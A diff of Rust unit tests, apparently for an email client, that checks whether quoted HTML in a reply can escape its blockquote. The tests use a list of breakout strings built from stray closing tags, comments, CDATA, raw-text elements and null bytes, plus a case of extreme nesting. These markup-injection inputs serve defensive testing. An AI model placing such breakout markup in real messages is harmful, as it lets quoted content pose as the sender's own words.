+        "<blockquote>a</blockquote></blockquote>ESCAPED",
+        "</div></blockquote></div>ESCAPED",
+        "</body></html>ESCAPED",
+        "</body></html><html><body>ESCAPED",
+        "<p>unclosed <b>bold <i>italic <div>block <table><tr><td>cell ESCAPED",
+        "<table><tr><td></blockquote>ESCAPED</td></tr></table>",
+        "<table></blockquote>ESCAPED",
+        "<table><blockquote></table></blockquote>ESCAPED",
+        "<ul><li></blockquote>ESCAPED",
+        "<!-- </blockquote> -->ESCAPED<!-- ",
+        "<!--></blockquote>ESCAPED-->",
+        "<![CDATA[</blockquote>]]>ESCAPED",
+        "<![CDATA[ ]]></blockquote>ESCAPED",
+        "<p title=\"</blockquote>ESCAPED\">x</p>ESCAPED",
+        "<a href=\"https://x.example/\"></blockquote>\">ESCAPED</a>",
+        "<img alt=\"</blockquote>ESCAPED\" src=\"cid:logo\">",
+        "<select><blockquote></select></blockquote>ESCAPED",
+        "<textarea></blockquote>ESCAPED</textarea></blockquote>ESCAPED",
+        "<xmp></blockquote>ESCAPED</xmp></blockquote>ESCAPED",
+        "<plaintext></blockquote>ESCAPED",
+        "<noscript></blockquote>ESCAPED</noscript></blockquote>ESCAPED",
+        "<template></blockquote>ESCAPED</template></blockquote>ESCAPED",
+        "<svg><foreignObject></blockquote>ESCAPED</foreignObject></svg></blockquote>ESCAPED",
+        "<math><mtext></blockquote>ESCAPED</mtext></math></blockquote>ESCAPED",
+        "<style></blockquote>ESCAPED</style></blockquote>ESCAPED",
+        "<script></blockquote>ESCAPED</script></blockquote>ESCAPED",
+        "<title></blockquote>ESCAPED</title></blockquote>ESCAPED",
+        "<p><blockquote><p></blockquote></p></blockquote>ESCAPED",
+        "<b><blockquote></b></blockquote>ESCAPED",
+        "<a><blockquote><a></blockquote></a></blockquote>ESCAPED",
+        "<object><blockquote></object></blockquote>ESCAPED",
+        "<frameset></blockquote>ESCAPED</frameset></blockquote>ESCAPED",
+        "&lt;/blockquote&gt;ESCAPED",
+        "<\0/blockquote>ESCAPED</\0blockquote>",
+        "</blockquote\n>ESCAPED",
+        "</BLOCKQUOTE >ESCAPED",
+        "</blockquote/>ESCAPED",
+    ];
+
+    #[test]
+    fn nothing_an_original_holds_gets_out_of_the_block_it_is_quoted_in() {
+        // The check itself: words after a block that did end are seen.
+        assert_eq!(
+            outside_blockquotes("<blockquote>in</blockquote>ESCAPED<blockquote>in</blockquote>"),
+            "ESCAPED"
+        );
+        let own = [LOGO];
+        let mut tried = 0;
+        for attempt in BREAKOUTS {
+            // As made from the original, and as sent from what was stored.
+            let stored = quote_html(attempt, &renamed(&[("logo", LOGO)]))
+                .unwrap_or_else(|| panic!("nothing to quote in {attempt:?}"));
+            for quote in [stored.html.as_str(), attempt] {
+                let Some(out) = outgoing_html_quoting(None, "MINE", &own, HEAD, quote) else {
+                    continue;
+                };
+                tried += 1;
+                // Read back by an HTML parser, the user's words and the head
+                // line are outside the quote block; nothing else is.
+                let outside = outside_blockquotes(&out.html);
+                assert_eq!(
+                    outside, "MINEOn 2026-12-23 09:14, Kiya &lt;kiya@asics.com&gt; wrote:",
+                    "{attempt:?} → {}",
+                    out.html
+                );
+                // The block is opened once at the top and closed last.
+                assert!(
+                    out.html.ends_with("</blockquote></body></html>\r\n"),
+                    "{attempt:?} → {}",
+                    out.html
+                );
+                assert_eq!(
+                    out.html.matches("<blockquote").count(),
+                    out.html.matches("</blockquote>").count(),
+                    "{attempt:?} → {}",
+                    out.html
+                );
+                assert_eq!(out.html.matches("<body").count(), 1, "{attempt:?}");
+                assert_eq!(out.html.matches("</body>").count(), 1, "{attempt:?}");
+                assert_eq!(out.html.matches("</html>").count(), 1, "{attempt:?}");
+                assert!(
+                    !out.html.contains("<!--") && !out.html.contains("CDATA"),
+                    "{attempt:?}"
+                );
+                // The same holds once this app has cleaned it as mail it received.
+                let read = sanitize_email_html(&out.html, 1, false).html;
+                assert_eq!(outside_blockquotes(&read), outside, "{attempt:?} → {read}");
+            }
+        }
+        assert!(tried >= BREAKOUTS.len(), "{tried}");
+    }
+
+    #[test]
+    fn nesting_too_deep_to_parse_is_not_quoted_as_html() {
+        let deep = "<blockquote>".repeat(5000) + "ESCAPED";
+        assert!(quote_html(&deep, &HashMap::new()).is_none());
+        assert!(outgoing_html_quoting(None, "MINE", &[], HEAD, &deep).is_none());
+        // Deep, but within what the parser takes: quoted, and closed.
+        let nested = "<blockquote>".repeat(200) + "inside";
+        let out = outgoing_html_quoting(None, "MINE", &[], HEAD, &nested).unwrap();
+        assert_eq!(out.html.matches("<blockquote").count(), 201);
+        assert_eq!(out.html.matches("</blockquote>").count(), 201);
+        assert!(!outside_blockquotes(&out.html).contains("inside"));
     }
 }
